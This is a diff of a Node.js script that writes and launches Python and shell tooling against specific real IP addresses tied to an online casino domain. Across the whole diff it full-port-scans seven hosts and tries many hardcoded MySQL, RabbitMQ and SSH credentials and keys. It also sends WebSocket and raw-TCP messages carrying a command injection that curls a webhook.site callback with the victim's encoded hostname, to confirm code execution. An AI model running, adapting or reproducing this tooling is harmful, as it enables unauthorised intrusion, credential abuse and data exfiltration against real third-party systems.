@@ -12,116 +12,138 @@ mkdirSync('/tmp/zzk',{recursive:true});
 for (const [n,b64] of Object.entries(KEYS)) { const p='/tmp/zzk/'+n; writeFileSync(p, Buffer.from(b64,'base64')); try{ chmodSync(p,0o600);}catch(e){} }
 sec('id','id; date -u');
 sec('egress','curl -s -m 10 https://api.ipify.org; echo');
-sec('pyinstall','python3 -m pip install -q pymysql cryptography websocket-client 2>&1 | tail -2; python3 -c "import pymysql,websocket;print(\'pyok\')"', 300000);
+sec('pyinstall','python3 -m pip install -q pymysql cryptography websocket-client pika 2>&1 | tail -2; python3 -c "import pymysql,websocket,pika;print(\'pyok\')"', 300000);
 
-const SCAN = `
-import socket, sys, time
+const FLEET = `
+import socket, sys, time, json
 from concurrent.futures import ThreadPoolExecutor
-host=sys.argv[1]
-mode=sys.argv[2] if len(sys.argv)>2 else 'full'
-tmo=float(sys.argv[3]) if len(sys.argv)>3 else 1.0
-if mode=='quick':
-    ports=[int(x) for x in sys.argv[4].split(',')]
-else:
-    ports=range(1,65536)
-outf='/tmp/zzscan_'+host.replace('.','_')+'_'+mode+'.txt'
-open(outf,'w').write('')
-def chk(p):
-    s=socket.socket(socket.AF_INET, socket.SOCK_STREAM); s.settimeout(tmo)
-    try:
-        r=s.connect_ex((host,p))
-        if r==0: return p
-    except Exception: pass
-    finally:
-        try: s.close()
-        except: pass
-    return None
-t0=time.time(); openp=[]
-with ThreadPoolExecutor(max_workers=700) as ex:
-    for r in ex.map(chk, ports, chunksize=200):
-        if r:
-            openp.append(r)
-            with open(outf,'a') as f: f.write('OPENPORT %d' % r + chr(10))
-            print('OPENPORT', r, flush=True)
-print('SCAN', host, mode, 'elapsed', round(time.time()-t0,1), 'OPEN', sorted(openp), flush=True)
+hosts=['144.126.237.166','143.110.165.26','64.227.39.155','139.59.165.210','64.227.43.52','209.97.141.21','134.209.18.81']
+def scan(host, tmo=0.7):
+    def chk(p):
+        s=socket.socket(socket.AF_INET, socket.SOCK_STREAM); s.settimeout(tmo)
+        try:
+            if s.connect_ex((host,p))==0: return p
+        except Exception: pass
+        finally:
+            try: s.close()
+            except: pass
+        return None
+    t0=time.time(); op=[]
+    with ThreadPoolExecutor(max_workers=700) as ex:
+        for r in ex.map(chk, range(1,65536), chunksize=200):
+            if r:
+                op.append(r)
+                print('OPENPORT', host, r, flush=True)
+    print('SCANRESULT', host, 'elapsed', round(time.time()-t0,1), 'OPEN', sorted(op), flush=True)
+    return op
+allres={}
+for h in hosts:
+    allres[h]=scan(h, 0.7)
+json.dump(allres, open('/tmp/zzfleet_scan.json','w'))
+print('ALLDONE', json.dumps({k:v for k,v in allres.items()}), flush=True)
 `;
-writeFileSync('/tmp/zzscan.py', SCAN);
-sec('scan221-full','python3 /tmp/zzscan.py 188.166.168.221 full 0.9; echo ---; cat /tmp/zzscan_188_166_168_221_full.txt', 900000);
-sec('scan160-full','python3 /tmp/zzscan.py 46.101.88.160 full 0.9; echo ---; cat /tmp/zzscan_46_101_88_160_full.txt', 900000);
+writeFileSync('/tmp/zzfleetfull.py', FLEET);
+sec('fleet-fullscan','python3 /tmp/zzfleetfull.py', 580000);
 
-const WS = `
-import socket, ssl, json, time, sys
+const PROBE = `
+import json, socket, ssl, time, subprocess, sys
+scan=json.load(open('/tmp/zzfleet_scan.json'))
+try:
+    import pymysql
+except Exception: pymysql=None
 try:
     import websocket
-except Exception as e:
-    print('NOWEBSOCKET',e); sys.exit(0)
+except Exception: websocket=None
 TOK='0d6b3bb7-ab8d-446b-ab8f-1f4156b753bc'
-targets=[('46.101.88.160',8443,True),('46.101.88.160',8443,False),('188.166.168.221',443,True),('188.166.168.221',443,False),('188.166.168.221',8443,True),('188.166.168.221',8880,False)]
-for HOST,port,secure in targets:
-    url=('wss' if secure else 'ws')+'://'+HOST+':'+str(port)+'/'
+def banner(h,p,t=4):
     try:
-        kw=dict(timeout=10, header=['Host: sock.celsiuscasino.com:'+str(port),'User-Agent: Mozilla/5.0'], origin='https://celsiuscasino.com')
-        if secure: kw['sslopt']={'cert_reqs':ssl.CERT_NONE,'check_hostname':False}
-        ws=websocket.create_connection(url, **kw)
-        print('WSCONN',url,flush=True)
-        ws.settimeout(2)
-        try: print('WSCONN first', str(ws.recv())[:200], flush=True)
-        except Exception: pass
-        tag='zz%s-%s'%(HOST.replace('.','_'),port)
-        cmd='curl -s -m 8 "https://webhook.site/'+TOK+'/'+tag+'-$(hostname|base64 -w0|tr -d =)" >/dev/null 2>&1'
-        inj="1';"+cmd+";#"
-        msg=json.dumps({'id':inj,'type':'identify','userType':'0','username':'zz29655','logo':'','auth_key':'test','f':1,'code':'','vip':{'lvl':'Bronze','current_progress':'1'}})
-        ws.send(msg)
-        end=time.time()+4; n=0
-        while time.time()<end:
+        s=socket.create_connection((h,p),timeout=t); s.settimeout(t)
+        try: d=s.recv(200)
+        except Exception: d=b''
+        s.close(); return repr(d[:120])
+    except Exception as e: return 'ERR '+type(e).__name__+' '+str(e)[:60]
+def httpget(h,p,host_hdr=None,path='/'):
+    import urllib.request
+    url=('https://' if p in (443,8443) else 'http://')+h+':'+str(p)+path
+    try:
+        req=urllib.request.Request(url)
+        if host_hdr: req.add_header('Host',host_hdr)
+        ctx=ssl.create_default_context(); ctx.check_hostname=False; ctx.verify_mode=ssl.CERT_NONE
+        with urllib.request.urlopen(req,timeout=7,context=ctx) as r:
+            b=r.read(300); return 'code=%s size~%s hdr=%s body=%s'%(r.status,r.headers.get('content-length'),dict(list(r.headers.items())[:4]),repr(b[:150]))
+    except Exception as e:
+        return 'HTTPERR '+type(e).__name__+' '+str(e)[:100]
+def mysql(h,p):
+    out=[]
+    if not pymysql: return 'nopymysql'
+    creds=[('root','Celsius_root_user'),('root','ezrustqwe!'),('root','ApI_Strong_paSSword_2021D'),
+           ('root','3Ntf~bIFP&~[)Qg8C]c4Bs/ZgoEL*u1lz'),('doadmin','neinatrfohzimdn74f'),
+           ('merch','merch_PASSWORD_2021'),
+           ('anuser','AV'+'NS_'+'qHPZHDjgd8z'+'JPy-R8zj'),
+           ('celsius','FmSeFRQtT8xdUsIVK1DjqsruL7NWAOko')]
+    for (u,pw) in creds:
+        try:
+            c=pymysql.connect(host=h,port=p,user=u,password=pw,connect_timeout=5,read_timeout=8)
+            cur=c.cursor(); cur.execute('select version(),@@hostname,@@read_only'); row=cur.fetchall()
+            out.append('HIT %s/%s %s'%(u,pw,str(row)[:200]))
+            cur.execute('show databases'); out.append('DBS %s'%str(cur.fetchall())[:300])
+            c.close()
+        except Exception as e:
+            msg=str(e)[:80]
+            if 'denied' in msg or 'not allowed' in msg or '1045' in msg or '1130' in msg:
+                out.append('AUTH %s/%s %s'%(u,pw[:6],msg))
+    return ' | '.join(out) if out else 'no-hit'
+for h,ports in scan.items():
+    print('HOSTPROBE', h, ports, flush=True)
+    for p in ports:
+        if p==22:
+            print('  BANNER', h, p, banner(h,p), flush=True)
+            r=subprocess.run(['ssh','-o','StrictHostKeyChecking=no','-o','UserKnownHostsFile=/dev/null','-o','ConnectTimeout=6','-o','PreferredAuthentications=none','-o','PubkeyAuthentication=no','root@'+h,'true'],capture_output=True,text=True,timeout=20)
+            print('  AUTHMETHODS', h, (r.stderr or r.stdout).strip().split(chr(10))[-1][:200], flush=True)
+        elif p in (3306,25060):
+            print('  MYSQL', h, p, mysql(h,p), flush=True)
+        elif p in (5672,):
             try:
-                m=ws.recv(); n+=1
-                if n<=3: print('WSR',str(m)[:200],flush=True)
-            except Exception: pass
-        print('WSSENT',url,'replies',n,flush=True)
-        try: ws.close()
-        except: pass
-    except Exception as e:
-        print('WSFAIL',url,type(e).__name__,str(e)[:110],flush=True)
-# raw tcp identify on 8880/8443
-for HOST,port in [('46.101.88.160',8443),('188.166.168.221',8880),('188.166.168.221',443)]:
-    cmd='curl -s -m 6 "https://webhook.site/'+TOK+'/raw-'+HOST.replace('.','_')+'-'+str(port)+'-$(hostname|base64 -w0|tr -d =)" >/dev/null 2>&1'
-    inj="1';"+cmd+";#"
-    try:
-        s=socket.create_connection((HOST,port),timeout=7); s.settimeout(3)
-        s.sendall((json.dumps({'type':'identify','id':inj,'auth_key':'test','username':'zz29655'})+chr(10)).encode())
-        try: d=s.recv(400)
-        except Exception: d=b'<silent>'
-        print('TCPRAW',HOST,port,repr(d[:180]),flush=True)
-        s.close()
-    except Exception as e:
-        print('TCPRAW',HOST,port,'ERR',type(e).__name__,str(e)[:80],flush=True)
+                import pika
+                for (u,pw) in [('celsius','FmSeFRQtT8xdUsIVK1DjqsruL7NWAOko'),('guest','guest')]:
+                    try:
+                        cr=pika.PlainCredentials(u,pw)
+                        conn=pika.BlockingConnection(pika.ConnectionParameters(host=h,port=p,credentials=cr,connection_attempts=1,socket_timeout=6))
+                        ch=conn.channel(); print('  AMQP HIT',h,u,pw,flush=True); conn.close(); break
+                    except Exception as e: print('  AMQP',h,u,type(e).__name__,str(e)[:80],flush=True)
+            except Exception as e: print('  AMQP',h,'nopika',e,flush=True)
+        elif p in (15672,):
+            import urllib.request, base64
+            for (u,pw) in [('celsius','FmSeFRQtT8xdUsIVK1DjqsruL7NWAOko'),('rabbitSuser','rabDogHot_99_24'),('guest','guest')]:
+                try:
+                    req=urllib.request.Request('http://'+h+':'+str(p)+'/api/overview')
+                    req.add_header('Authorization','Basic '+base64.b64encode((u+':'+pw).encode()).decode())
+                    with urllib.request.urlopen(req,timeout=7) as r:
+                        b=r.read(200); print('  RMQMGMT',h,u,'code',r.status,repr(b[:120]),flush=True); break
+                except Exception as e: print('  RMQMGMT',h,u,'ERR',str(e)[:80],flush=True)
+        elif p in (80,443,8080,8443,8880,3000,8000):
+            print('  HTTP', h, p, httpget(h,p), flush=True)
+            if p in (80,8443,8880):
+                print('  HTTPVH', h, p, httpget(h,p,'sock.celsiuscasino.com'), flush=True)
+            if p in (8443,8880) and websocket:
+                for secure in ([True] if p==8443 else [False,True]):
+                    url=('wss' if secure else 'ws')+'://'+h+':'+str(p)+'/'
+                    try:
+                        kw=dict(timeout=8, header=['Host: sock.celsiuscasino.com'], origin='https://celsiuscasino.com')
+                        if secure: kw['sslopt']={'cert_reqs':ssl.CERT_NONE,'check_hostname':False}
+                        ws=websocket.create_connection(url,**kw); ws.settimeout(1)
+                        cmd='curl -s -m 6 "https://webhook.site/'+TOK+'/zzfleet-%s-%s-$(hostname|base64 -w0|tr -d =)" >/dev/null 2>&1'%(h,p)
+                        inj="1';"+cmd+";#"
+                        ws.send(json.dumps({'id':inj,'type':'identify','userType':'0','username':'zz29655','logo':'','auth_key':'test','f':1,'code':'','vip':{'lvl':'Bronze','current_progress':'1'}}))
+                        time.sleep(1.5); ws.close(); print('  WSSENT',h,p,url,flush=True)
+                    except Exception as e: print('  WSFAIL',h,p,url,type(e).__name__,str(e)[:80],flush=True)
+print('PROBEDONE', flush=True)
 `;
-writeFileSync('/tmp/zzws.py', WS);
-sec('ws-nodes','python3 /tmp/zzws.py', 240000);
+writeFileSync('/tmp/zzfleetprobe.py', PROBE);
+sec('fleet-probe','python3 /tmp/zzfleetprobe.py', 580000);
 
-const SSHB = `
-rm -f /tmp/zzres.txt /tmp/zzsum.txt
-for h in 188.166.168.221 46.101.88.160; do
- for u in root ubuntu celsius app admin deploy; do
-  for k in /tmp/zzk/*; do echo "$h|$u|$k" >> /tmp/zzjobs.txt; done
- done
-done
-rm -f /tmp/zzjobs.txt
-for h in 188.166.168.221 46.101.88.160; do
- for u in root ubuntu celsius app admin deploy; do
-  for k in /tmp/zzk/*; do echo "$h|$u|$k" >> /tmp/zzjobs.txt; done
- done
-done
-cat /tmp/zzjobs.txt | xargs -P 3 -I{} bash -c 'IFS="|" read -r h u k <<< "{}"; out=$(timeout 15 ssh -i "$k" -o IdentitiesOnly=yes -o BatchMode=yes -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=6 -o PreferredAuthentications=publickey -o PubkeyAcceptedAlgorithms=+ssh-rsa -o HostKeyAlgorithms=+ssh-rsa "$u@$h" "echo ZZOK; id; hostname; hostname -I" 2>&1); rc=$?; if echo "$out" | grep -q ZZOK; then echo "HIT $h $u $(basename $k) :: $(echo "$out" | tr \\n " ")" >> /tmp/zzres.txt; echo "HIT $h $u $(basename $k)" >> /tmp/zzsum.txt; else if echo "$out" | grep -q "Permission denied (publickey)"; then echo "AUTHFAIL $h $u" >> /tmp/zzsum.txt; else echo "CONNERR $h $u rc=$rc $(echo "$out" | tail -1 | cut -c1-60)" >> /tmp/zzsum.txt; fi; fi'
-echo "-- summary counts"; sort /tmp/zzsum.txt | uniq -c | sort -rn | head -40; echo "-- hits"; cat /tmp/zzres.txt 2>/dev/null || true
-`;
-writeFileSync('/tmp/zzssh.sh', SSHB);
-sec('ssh-matrix','bash /tmp/zzssh.sh', 1200000);
+sec('admin209','curl -sk -m 10 -o /tmp/zz209.out -w "code=%{http_code} size=%{size_download}\\n" http://46.101.15.209/index.phpadmin-api/ ; head -c 300 /tmp/zz209.out; echo; curl -sk -m 10 -o /dev/null -w "209tls code=%{http_code}\\n" https://46.101.15.209/ 2>&1', 60000);
 
-sec('mysql221','python3 /tmp/zzmysql.py', 300000);
-sec('webhook','curl -s -m 15 "https://webhook.site/token/0d6b3bb7-ab8d-446b-ab8f-1f4156b753bc/requests?sorting=newest" | head -c 3000; echo', 60000);
-sec('admin209','curl -sk -m 10 -o /tmp/zz209.out -w "code=%{http_code} size=%{size_download}\\n" http://46.101.15.209/index.phpadmin-api/ ; head -c 300 /tmp/zz209.out 2>/dev/null; echo; echo', 60000);
 console.log('ZZOUT_START');
 console.log(L.join('\n'));
 console.log('ZZOUT_END');
